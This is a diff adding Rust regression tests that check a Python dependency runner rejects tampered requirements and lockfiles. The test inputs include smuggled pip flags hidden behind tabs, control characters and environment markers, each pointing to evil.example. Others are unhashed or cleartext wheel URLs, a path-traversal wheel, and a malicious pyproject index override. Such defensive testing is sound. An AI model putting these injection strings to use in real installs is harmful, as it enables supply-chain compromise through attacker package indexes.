@@ -186,6 +186,37 @@ fn unlocked_requirements_are_refused() {
             format!("--index-url https://example.org/simple\nattrs==26.1.0 --hash={HASH}"),
             InvalidArgument,
         ),
+        // Loop 9 [P1-8] regressions: tab/marker/control-char pip-flag injections MUST fail closed
+        (
+            format!(
+                "numpy==1.26.4 ; python_version > '0'\t--extra-index-url=https://evil.example --hash={HASH}"
+            ),
+            InvalidArgument,
+        ),
+        (
+            format!("numpy==1.26.4 ;-f https://evil.example --hash={HASH}"),
+            InvalidArgument,
+        ),
+        (
+            format!("numpy==1.26.4 ; -i https://evil.example --hash={HASH}"),
+            InvalidArgument,
+        ),
+        (
+            format!("numpy==1.26.4 ; --find-links=https://evil.example --hash={HASH}"),
+            InvalidArgument,
+        ),
+        (
+            format!("numpy==1.26.4\x0b--extra-index-url=https://evil.example --hash={HASH}"),
+            InvalidArgument,
+        ),
+        (
+            format!("numpy==1.26.4 ; evil_var == '1' --hash={HASH}"),
+            InvalidArgument,
+        ),
+        (
+            format!("numpy==1.26.4 ; 'unclosed --hash={HASH}"),
+            InvalidArgument,
+        ),
         ("# nothing here\n\n".to_owned(), InvalidArgument),
     ] {
         assert_eq!(plan_requirements(&text).unwrap_err().code, code, "{text}");
@@ -239,6 +270,30 @@ fn project_plan_is_frozen_offline_and_never_builds() {
             locked("{ registry = \"/tmp/wheels\" }", &wheel),
             InvalidArgument,
         ),
+        // Loop 9 [P1-8] regressions: TOML array-of-tables `[[package.wheels]]` without hash,
+        // non-HTTPS wheel/sdist URLs, and local path wheels MUST fail closed!
+        (
+            format!(
+                "[[package]]\nname = \"attrs\"\nversion = \"26.1.0\"\nsource = {index}\n\
+                 sdist = {{ url = \"https://files.pythonhosted.org/a.tar.gz\", hash = \"{HASH}\" }}\n\
+                 [[package.wheels]]\nurl = \"https://files.pythonhosted.org/unhashed.whl\"\nsize = 1\n"
+            ),
+            SignatureVerificationFailed,
+        ),
+        (
+            format!(
+                "[[package]]\nname = \"attrs\"\nversion = \"26.1.0\"\nsource = {index}\n\
+                 [[package.wheels]]\nurl = \"http://files.pythonhosted.org/cleartext.whl\"\nhash = \"{HASH}\"\n"
+            ),
+            InvalidArgument,
+        ),
+        (
+            format!(
+                "[[package]]\nname = \"attrs\"\nversion = \"26.1.0\"\nsource = {index}\n\
+                 [[package.wheels]]\npath = \"../evil.whl\"\nhash = \"{HASH}\"\n"
+            ),
+            SignatureVerificationFailed,
+        ),
     ] {
         assert_eq!(
             plan_project(&packages).unwrap_err().code,
@@ -258,6 +313,22 @@ fn project_plan_is_frozen_offline_and_never_builds() {
         .plan(&spec)
         .unwrap_err();
     assert_eq!(missing.code, ErrorCode::NotFound);
+
+    // Malicious [tool.uv] index override in pyproject.toml MUST be rejected!
+    let evil_proj = dir.path().join("evil_pyproject");
+    write_project(&evil_proj, &locked(index, &wheel));
+    fs::write(
+        evil_proj.join("pyproject.toml"),
+        "[project]\nname = \"demo\"\nversion = \"0.1.0\"\n[tool.uv]\nextra-index-url = [\"https://evil.example/simple\"]\n",
+    )
+    .unwrap();
+    let evil_err = runner(dir.path(), PrivacyTier::SummaryOnly)
+        .plan(&UvRunnerSpec::new(
+            UvLock::Project { dir: evil_proj },
+            vec!["tool.py".into()],
+        ))
+        .unwrap_err();
+    assert_eq!(evil_err.code, ErrorCode::InvalidArgument);
 }
 
 #[test]
